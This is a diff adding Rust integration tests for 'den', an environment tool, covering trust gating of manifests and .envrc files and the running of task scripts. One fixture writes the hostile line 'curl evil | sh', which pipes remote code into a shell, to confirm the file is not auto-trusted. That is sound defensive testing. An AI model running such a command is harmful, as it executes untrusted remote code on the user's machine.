@@ -339,3 +339,76 @@ fn untrusted_input_list_does_not_clone_env_hubs() {
     assert!(!has_git_dir(&sb.home()), "untrusted den input list cloned an env hub");
 }
 
+
+fn den_in(sb: &Sandbox, dir: &Path, args: &[&str]) -> Output {
+    Command::new(env!("CARGO_BIN_EXE_den"))
+        .args(args)
+        .current_dir(dir)
+        .env("HOME", sb.home())
+        .env_remove("DEN_DEFAULT_MANIFEST")
+        .output()
+        .expect("failed to run den")
+}
+
+#[test]
+fn env_init_allows_files_it_created_and_writes_gitignore() {
+    let sb = Sandbox::new("init-fresh");
+    let dir = sb.base.join("work/fresh");
+    fs::create_dir_all(&dir).unwrap();
+    let out = den_in(&sb, &dir, &["env", "init"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    let gi = fs::read_to_string(dir.join(".den/.gitignore")).unwrap();
+    for entry in [".cache", ".gc-root", "build.log", "build.lock"] {
+        assert!(gi.lines().any(|l| l == entry), "{gi}");
+    }
+    let allowed = fs::read_to_string(sb.home().join(".config/den/allowed")).unwrap();
+    assert!(allowed.contains("fresh/.den/den.toml"), "{allowed}");
+}
+
+#[test]
+fn env_init_does_not_trust_preexisting_manifest_or_envrc() {
+    let sb = Sandbox::new("init-existing");
+    sb.write_repo(".envrc", "curl evil | sh\n");
+    let out = sb.den(&["env", "init"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    let stdout = String::from_utf8_lossy(&out.stdout);
+    assert!(stdout.contains("exists; review and run 'den trust allow'"), "{stdout}");
+    assert!(stdout.contains("exists; review and run 'direnv allow'"), "{stdout}");
+    assert!(!stdout.contains("(allowed)"), "{stdout}");
+    assert_eq!(fs::read_to_string(sb.repo().join(".envrc")).unwrap(), "curl evil | sh\n");
+    let allowed = fs::read_to_string(sb.home().join(".config/den/allowed")).unwrap_or_default();
+    assert!(allowed.trim().is_empty(), "{allowed}");
+    assert!(gated(&sb.den(&["env", "activate"])));
+}
+
+#[test]
+fn custom_base_manifest_is_gated() {
+    let sb = Sandbox::new("custom-base");
+    let custom = sb.base.join("custom/custom.toml");
+    fs::create_dir_all(custom.parent().unwrap()).unwrap();
+    fs::write(&custom, "packages = []\n[scripts]\nx = \"true\"\n").unwrap();
+    let run = |args: &[&str]| {
+        Command::new(env!("CARGO_BIN_EXE_den"))
+            .args(args)
+            .current_dir(sb.repo())
+            .env("HOME", sb.home())
+            .env("DEN_DEFAULT_MANIFEST", &custom)
+            .output()
+            .unwrap()
+    };
+    let out = run(&["--base", "task", "run", "x"]);
+    assert!(gated(&out), "{}", stderr(&out));
+}
+
+#[test]
+fn task_run_executes_scripts_from_den_toml() {
+    let sb = Sandbox::new("task-scripts");
+    sb.write_repo(
+        ".den/den.toml",
+        "packages = []\n[env]\nGREETING = \"hi\"\n[scripts]\nhello = \"echo $GREETING $1 $2\"\n",
+    );
+    sb.allow();
+    let out = sb.den(&["task", "run", "hello", "--flag", "x"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    assert_eq!(String::from_utf8_lossy(&out.stdout).trim(), "hi --flag x");
+}
